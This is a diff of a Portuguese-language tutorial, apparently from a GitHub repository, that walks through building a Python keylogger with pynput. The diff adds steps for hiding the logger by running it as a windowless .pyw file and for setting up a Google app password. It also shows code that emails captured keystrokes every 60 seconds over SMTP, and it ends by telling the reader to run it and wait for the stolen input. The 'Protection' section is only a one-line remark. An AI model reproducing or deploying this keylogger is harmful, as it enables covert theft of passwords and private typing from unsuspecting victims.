@@ -126,7 +126,7 @@ if __name__=="__main__":
 **Com isso vamos praticar e entender como funciona**
 ````ruby
 
-#Sera importado a biblioteca pynput e a funçao keyboard.
+#Sera importado a biblioteca pynput e a função keyboard.
 from pynput import keyboard
 
 #Iremos ignorar algumas teclas para não ficar poluido.
@@ -169,10 +169,16 @@ Agora é só executar que ele começa a pegar tudo que é digitado e aloca ao um
 * ele ficara em 2° plano, mas ele fica exposto, para deixa-lo furtivo basta modificar o nome do codigo fonte colocando `w` se for windows.
 <img width="94" height="26" alt="dssss" src="https://github.com/user-attachments/assets/cbd642a3-3092-4d8d-a4db-fc1daaa1bd8e" />
 
-Com isso temos o keylogger feito e furtiivo, por enquanto ele capta e manda de forma não remota, configuraremos ele para mandar remotamente.  \
+Com isso temos o keylogger feito e furtiivo, por enquanto ele capta e manda de forma não remota, configuraremos ele para mandar remotamente. 
 
-**Fazeremos o keylogger captar e mandar remotamente o conteudo**
+
+**Fazeremos o keylogger captar e mandar remotamente o conteudo.**
+> - Fazeremos uma conta teste, que será o local de entrega. </br>
+> * Depois pegaremos uma chave no `https://myacount.google.com/applications.passwords.` </br>
+> + Depois criar uma chave para a aplicaçao do python.
+
 ````ruby
+#Sera importado á biblioteca pynput, a smtplib, a email.mime.text e a threading, sera utilizado as funções keyboard, a MIMEText e a Timer.
 from pynput import keyboard
 import smtplib
 from email.mime.text import MIMEText
@@ -206,7 +212,8 @@ def enviar_email():
     
     #Cronometro de envio.
     Timer(60, enviar_email).start()
-    
+
+#Teclas.    
 def on_press(key):
     global log
     try:
@@ -224,11 +231,15 @@ def on_press(key):
         else:
             pass #Essa funçao ira ignorar outras teclas como: ctrl, shift entre outras.
         
-#Start do keylogger e do envio remoto auto.
+#Start do keylogger e do envio remoto autom.
 with keyboard.Listener(on_press=on_press) as listener:
     enviar_email()
     listener.join()
 ````    
-                                    
+
+Com tudo pronto é só executar o código e esperar o e-mail com as coisas capturadas.
+
+# 🔒 Protection
+Que massa e perigoso isso que foi mostrado, esses malwares são executados dia a dia sem ninguém saber e caem neles por descuido.
                    
 
